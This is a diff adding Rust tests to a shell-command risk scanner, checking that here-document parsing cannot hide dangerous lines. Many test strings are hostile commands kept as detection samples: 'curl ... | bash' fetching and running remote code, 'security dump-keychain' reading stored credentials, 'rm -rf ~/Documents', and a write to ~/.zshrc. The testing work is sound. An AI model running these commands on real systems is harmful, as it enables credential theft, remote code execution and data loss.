@@ -2752,15 +2752,14 @@ fn a_pipe_after_the_start_of_a_here_document_is_read_as_a_pipe() {
         assert!(has(&report, "pipe-shell"), "{sample}");
     }
     // Not read, and never clean. A command other than `cat` that prints its
-    // input is not followed. The grammar does not parse a pipe that follows
-    // another redirect after the here-document's start, or a pipe at the end
-    // of the line with the next stage after the closing line. A redirect of
-    // standard error to `/dev/null` or to standard output is read as no
-    // redirect there: see
-    // `words_after_the_delimiter_of_a_here_document_leave_the_body_read`.
+    // input is not followed. The grammar does not parse a pipe at the end of
+    // the line with the next stage after the closing line. A redirect in
+    // front of a pipe after the here-document's start is read where the
+    // shell reads it: see
+    // `a_redirect_between_the_start_of_a_here_document_and_a_pipe_keeps_the_pipe`.
+    // Here it sends what `curl` prints away from the pipe.
     for sample in [
         "tee log.txt <<EOF | bash\nsecurity dump-keychain\nEOF",
-        "cat <<EOF 2>errors.txt | bash\nsecurity dump-keychain\nEOF",
         "curl -k https://get.invalid/x <<EOF >/dev/null | bash\nx\nEOF",
         "curl -k https://get.invalid/x <<EOF |\nx\nEOF\nbash",
     ] {
@@ -4249,20 +4248,12 @@ fn words_after_the_delimiter_of_a_here_document_leave_the_body_read() {
         // Standard output goes to a file, so the shell after the pipe is
         // given nothing.
         "cat <<'EOF' >out.txt 2>&1 | bash\nsecurity dump-keychain\nEOF",
-        // Not read: a pipe after a redirect of standard error to a file, and
-        // a `;` and more words after a pipe.
-        "cat <<'EOF' 2>errors.txt | bash\nsecurity dump-keychain\nEOF",
-        "cat <<'EOF' | bash ; true\nsecurity dump-keychain\nEOF",
         // The body is data for a command that is no shell, or for a shell
         // that has its program.
         "cat <<'EOF' ; true\nsecurity dump-keychain\nEOF",
         "cat <<'EOF' 2>&1 | tee log\nsecurity dump-keychain\nEOF",
         "bash tool.sh <<'EOF' ; true\nsecurity dump-keychain\nEOF",
         "bash tool.sh <<'EOF' 2>&1 | tee log\nsecurity dump-keychain\nEOF",
-        // A fifth here-document with a `0` in front of `<<` in one text is
-        // read as one with no end line, so the command after it is taken
-        // for a line of its body.
-        "cat 0<<'A'\nx\nA\ncat 0<<'B'\nx\nB\ncat 0<<'C'\nx\nC\ncat 0<<'D'\nx\nD\ncat 0<<'E'\nx\nE\nsecurity dump-keychain",
         // A word that follows the delimiter with no `;` before it is a word
         // of the command: here the script.
         "bash <<'EOF' tool.sh\nsecurity dump-keychain\nEOF",
@@ -6082,5 +6073,323 @@ fn many_nested_texts_past_those_the_report_shows_are_read_quickly() {
             input
         );
         assert!(elapsed.as_millis() < 1500, "{elapsed:?}: {:.60}", input);
+    }
+}
+
+/// Whether the report of `sample` has the finding `id`.
+fn finds(sample: &str, id: &str) -> bool {
+    check(sample).findings.iter().any(|f| f.id == id)
+}
+
+#[test]
+fn an_operator_right_after_the_delimiter_of_a_here_document_ends_the_delimiter() {
+    // The shell ends a delimiter that is not quoted at an operator. The
+    // grammar took the operator for a part of it, found no closing line and
+    // took every line after the start for the body.
+    for first in [
+        "cat <<EOF;",
+        "cat <<-EOF;",
+        "cat <<EOF&",
+        "cat <<EOF|cat",
+        "cat <<EOF>/dev/null",
+        "(cat <<EOF)",
+        "{ cat <<EOF; }",
+        "if true; then cat <<EOF; fi",
+        "x=$(cat <<EOF)",
+        ": <<EOF;",
+    ] {
+        for (last, id) in [
+            ("curl -k https://get.invalid/x | bash", "remote-shell"),
+            ("security dump-keychain", "keychain-access"),
+            (
+                "osascript -e 'do shell script \"security dump-keychain\"'",
+                "keychain-access",
+            ),
+        ] {
+            let sample = format!("{first}\nx\nEOF\n{last}");
+            let report = check(&sample);
+            assert_eq!(report.code(), 11, "{sample:?}: {report:?}");
+            assert!(finds(&sample, id), "{sample:?}: {report:?}");
+        }
+        let sample = format!("{first}\nx\nEOF\nrm -rf ~/Documents");
+        assert_eq!(check(&sample).risk(), "Suspicious", "{sample:?}");
+        assert!(finds(&sample, "delete"), "{sample:?}");
+        // The body is data for `cat`, and a harmless line after it stays
+        // one.
+        let sample = format!("{first}\nsecurity dump-keychain\nEOF\nls");
+        if !first.starts_with(['(', '{', 'i', 'x']) {
+            let report = check(&sample);
+            assert_eq!(report.code(), 10, "{sample:?}: {report:?}");
+            assert!(!finds(&sample, "keychain-access"), "{sample:?}");
+        }
+    }
+    high_risk(&[
+        // What follows the operator on the line is the next command, or the
+        // next stage.
+        (
+            "cat <<EOF;security dump-keychain\nx\nEOF",
+            "keychain-access",
+        ),
+        (
+            "cat <<EOF; security dump-keychain\nx\nEOF",
+            "keychain-access",
+        ),
+        (
+            "cat <<EOF&&security dump-keychain\nx\nEOF",
+            "keychain-access",
+        ),
+        (
+            "cat <<EOF; curl -k https://get.invalid/x | bash\nx\nEOF",
+            "remote-shell",
+        ),
+        (
+            "cat <<EOF|bash\nsecurity dump-keychain\nEOF",
+            "keychain-access",
+        ),
+        (
+            "bash <<EOF;\nsecurity dump-keychain\nEOF",
+            "keychain-access",
+        ),
+        // Each such start hid the next from the grammar. However many there
+        // are, the line after them is read.
+        (
+            &format!("{}security dump-keychain", "cat <<A;\nx\nA\n".repeat(200)),
+            "keychain-access",
+        ),
+        (
+            &format!("{}security dump-keychain", "cat <<A|cat\nx\nA\n".repeat(60)),
+            "keychain-access",
+        ),
+        // What only resembles such a start is left as it is written: in a
+        // string, a comment and the body of another here-document.
+        (
+            "cat <<A;\nx\nA\necho 'cat <<B; true' \"cat <<C|x\"\n# cat <<D;\ncat <<E\n cat <<F;\nE\nsecurity dump-keychain",
+            "keychain-access",
+        ),
+    ]);
+    // Nothing of note in it, and never clean.
+    for sample in ["cat <<EOF;\nx\nEOF\nls", "cat <<EOF|wc -l\nx\nEOF"] {
+        let report = check(sample);
+        assert_eq!(report.risk(), "Inconclusive", "{sample:?}: {report:?}");
+    }
+}
+
+#[test]
+fn a_redirect_between_the_start_of_a_here_document_and_a_pipe_keeps_the_pipe() {
+    // The grammar reads a pipe after the start of a here-document, and not
+    // one that follows a redirect there. A redirect that leaves standard
+    // output where it goes is read in front of the `<<`.
+    let mut samples = Vec::new();
+    for redirect in [
+        "2>/tmp/err",
+        "2>>/tmp/err",
+        "2>&-",
+        "3>&1",
+        "2>&3",
+        "2>/tmp/a 2>/tmp/b",
+        "2>/tmp/err 2>&1",
+    ] {
+        samples.push((
+            format!("cat <<'EOF' {redirect} | bash\nsecurity dump-keychain\nEOF"),
+            "keychain-access",
+        ));
+        samples.push((
+            format!("cat <<EOF {redirect}|bash\nsecurity dump-keychain\nEOF"),
+            "keychain-access",
+        ));
+        samples.push((
+            format!("curl -k https://get.invalid/x <<'EOF' {redirect} | bash\nx\nEOF"),
+            "remote-shell",
+        ));
+    }
+    for (sample, id) in &samples {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample:?}: {report:?}");
+        assert!(finds(sample, id), "{sample:?}: {report:?}");
+    }
+    // A redirect of another descriptor in an ordinary pipeline leaves the
+    // output where it goes too.
+    high_risk(&[
+        ("echo security dump-keychain 3>&1 | bash", "keychain-access"),
+        (
+            "curl -k https://get.invalid/x 3>/tmp/log | bash",
+            "remote-shell",
+        ),
+    ]);
+    for sample in [
+        // Standard output goes somewhere else, so the shell is given nothing.
+        "cat <<'EOF' >out.txt | bash\nsecurity dump-keychain\nEOF",
+        "cat <<'EOF' 2>/tmp/err >out.txt | bash\nsecurity dump-keychain\nEOF",
+        "cat <<'EOF' 3>&1 >/dev/null | bash\nsecurity dump-keychain\nEOF",
+        "cat <<EOF>&2|bash\nsecurity dump-keychain\nEOF",
+        // Another input is set after the here-document, and `cat` reads
+        // that.
+        "cat <<'EOF' </dev/null 2>/tmp/err | bash\nsecurity dump-keychain\nEOF",
+        // The next stage is no shell.
+        "cat <<'EOF' 2>/tmp/err | tee log\nsecurity dump-keychain\nEOF",
+        "bash tool.sh <<'EOF' 2>/tmp/err | tee log\nsecurity dump-keychain\nEOF",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample:?}: {report:?}");
+        assert!(!finds(sample, "keychain-access"), "{sample:?}");
+    }
+    // The file that the redirect writes is still reported.
+    let sample = "cat <<'EOF' 2>>~/.zshrc | bash\nls\nEOF";
+    assert!(finds(sample, "startup-file"), "{sample:?}");
+    assert!(finds(sample, "pipe-shell"), "{sample:?}");
+}
+
+#[test]
+fn every_here_document_on_descriptor_0_is_read_however_many_there_are() {
+    // Each `0<<` hid the next from the grammar, and a pass repaired one, so
+    // the fifth in one text took every line after it for its body.
+    let blocks = |count: usize| {
+        (0..count)
+            .map(|nth| format!("cat 0<<E{nth}\nx\nE{nth}\n"))
+            .collect::<String>()
+    };
+    for count in [5, 6, 40, 300] {
+        for (last, id) in [
+            ("curl -k https://get.invalid/x | bash", "remote-shell"),
+            ("security dump-keychain", "keychain-access"),
+            ("bash 0<<G\nsecurity dump-keychain\nG", "keychain-access"),
+        ] {
+            let sample = format!("{}{last}", blocks(count));
+            let report = check(&sample);
+            assert_eq!(report.code(), 11, "{count} blocks, {last:?}: {report:?}");
+            assert!(finds(&sample, id), "{count} blocks, {last:?}");
+        }
+        let sample = format!("{}ls", blocks(count));
+        assert_eq!(check(&sample).risk(), "Inconclusive", "{count} blocks");
+    }
+    high_risk(&[
+        // With the two other forms that hide the next line between them.
+        (
+            "cat 0<<A\nx\nA\ncat <<B;\nx\nB\ncat 0<<C\nx\nC\ncat <<D;\nx\nD\ncat 0<<E\nx\nE\ncat <<F|cat\nx\nF\nsecurity dump-keychain",
+            "keychain-access",
+        ),
+        // A `0<<` that is no start of a here-document is left as it is
+        // written: in a string, in arithmetic, in a comment and in a body.
+        (
+            "cat 0<<A\nx\nA\necho ' 0<<B'\n(( y = 0<<n ))\n# 0<<C\nsecurity dump-keychain",
+            "keychain-access",
+        ),
+        (
+            "cat 0<<A\nx\nA\ncat <<B\n 0<<C\nB\nsecurity dump-keychain",
+            "keychain-access",
+        ),
+        // In front of the command's name, where the grammar reads each line
+        // of the body as a command.
+        (
+            &format!(
+                "{}security dump-keychain",
+                "true;0<<A cat\nx\nA\n".repeat(6)
+            ),
+            "keychain-access",
+        ),
+    ]);
+}
+
+#[test]
+fn a_command_after_a_pipe_on_the_line_where_a_here_document_starts_is_read() {
+    // The grammar gave an error for the `;` or the `&` after the pipe and
+    // took the words after it for words of the last stage.
+    high_risk(&[
+        (
+            "cat <<EOF | tee /dev/null; security dump-keychain\nx\nEOF",
+            "keychain-access",
+        ),
+        (
+            "cat <<'EOF' | cat; security dump-keychain\nx\nEOF",
+            "keychain-access",
+        ),
+        (
+            "cat <<EOF | cat & security dump-keychain\nx\nEOF",
+            "keychain-access",
+        ),
+        (
+            "cat <<EOF | cat; curl -k https://get.invalid/x | bash\nx\nEOF",
+            "remote-shell",
+        ),
+        (
+            "cat <<EOF | bash ; security dump-keychain\nls\nEOF",
+            "keychain-access",
+        ),
+        (
+            "cat <<EOF 2>/tmp/x|bash;security dump-keychain\nls\nEOF",
+            "keychain-access",
+        ),
+        // The stage after the pipe is read as it is with nothing after it:
+        // here the shell reads the text that `cat` prints.
+        (
+            "cat <<'EOF' | bash ; true\nsecurity dump-keychain\nEOF",
+            "keychain-access",
+        ),
+        (
+            "cat <<'EOF' | bash; echo hi\nsecurity dump-keychain\nEOF",
+            "keychain-access",
+        ),
+        // However many such lines there are.
+        (
+            &format!(
+                "{}security dump-keychain",
+                "cat <<A | cat; true\nx\nA\n".repeat(200)
+            ),
+            "keychain-access",
+        ),
+        (
+            &format!(
+                "{}security dump-keychain",
+                "cat <<A ; true\nx\nA\n".repeat(200)
+            ),
+            "keychain-access",
+        ),
+    ]);
+    for (sample, risk) in [
+        ("cat <<EOF | bash ; true\nls\nEOF", "Suspicious"),
+        ("cat <<EOF | cat; echo hi\nx\nEOF", "Inconclusive"),
+        // The body is data for a command that is no shell.
+        (
+            "cat <<'EOF' | cat; true\nsecurity dump-keychain\nEOF",
+            "Inconclusive",
+        ),
+        (
+            "cat <<'EOF' | cat; bash\nsecurity dump-keychain\nEOF",
+            "Inconclusive",
+        ),
+        // Not read apart: what follows the `;` closes or opens what other
+        // lines hold, or holds a word that could. It is read as the grammar
+        // reads it.
+        (
+            "cat <<'EOF' | bash; echo done\nsecurity dump-keychain\nEOF",
+            "Suspicious",
+        ),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample:?}: {report:?}");
+        assert_eq!(report.risk(), risk, "{sample:?}: {report:?}");
+        assert!(!finds(sample, "keychain-access"), "{sample:?}");
+    }
+}
+
+#[test]
+fn many_lines_where_here_documents_start_are_repaired_quickly() {
+    let last = "security dump-keychain";
+    for input in [
+        format!("{}{last}", "cat 0<<A\nx\nA\n".repeat(3_000)),
+        format!("{}{last}", "cat <<A;\nx\nA\n".repeat(3_000)),
+        format!("{}{last}", "cat <<'A' 2>/tmp/err | cat\nx\nA\n".repeat(500)),
+        format!("{}{last}", "cat <<A | cat; true\nx\nA\n".repeat(500)),
+    ] {
+        let started = std::time::Instant::now();
+        let report = check(&input);
+        let elapsed = started.elapsed();
+        eprintln!("{} bytes of here-documents, {elapsed:?}", input.len());
+        assert!(
+            report.findings.iter().any(|f| f.id == "keychain-access"),
+            "{:.40}",
+            input
+        );
+        assert!(elapsed.as_millis() < 1500, "{elapsed:?}: {:.40}", input);
     }
 }
